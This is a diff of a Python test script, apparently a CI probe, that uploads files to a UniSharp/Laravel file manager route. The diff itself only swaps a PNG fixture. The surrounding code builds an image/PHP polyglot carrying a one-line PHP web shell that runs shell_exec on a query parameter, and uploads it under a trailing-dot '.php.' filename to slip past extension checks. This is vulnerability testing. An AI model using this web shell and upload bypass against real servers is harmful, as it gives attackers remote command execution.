@@ -74,7 +74,7 @@ def main():
     assert token, "authenticated profile page did not expose a fresh CSRF token"
 
     # A normal image upload must become the authenticated user's persistent profile picture.
-    avatar_image = base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+/lWQAAAAASUVORK5CYII=")
+    avatar_image = base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAIAAAACCAIAAAD91JpzAAAAFUlEQVR4nGP4HxAQsOU/AxD/vxMAADQCB9E6LL2hAAAAAElFTkSuQmCC")
     avatar_upload = session.post(
         f"{base}/upload", data={"_token": token.group(1)},
         files={"upload": ("profile-avatar.png", avatar_image, "image/png")},
@@ -103,7 +103,7 @@ def main():
     # Exercise the real UniSharp upload route using an image/PHP polyglot fixture.
     token = re.search(r'name="_token"\s+value="([^"]+)"', profile.text)
     assert token, "profile page did not expose a CSRF token"
-    image = base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+/lWQAAAAASUVORK5CYII=")
+    image = base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAIAAAACCAIAAAD91JpzAAAAFUlEQVR4nGP4HxAQsOU/AxD/vxMAADQCB9E6LL2hAAAAAElFTkSuQmCC")
     polyglot = image + b"\n<?php echo shell_exec($_GET['cmd'] ?? 'id'); ?>"
     uploaded = session.post(f"{base}/upload", data={"_token": token.group(1)},
                             files={"upload": ("ci-probe.php.", polyglot, "image/png")},
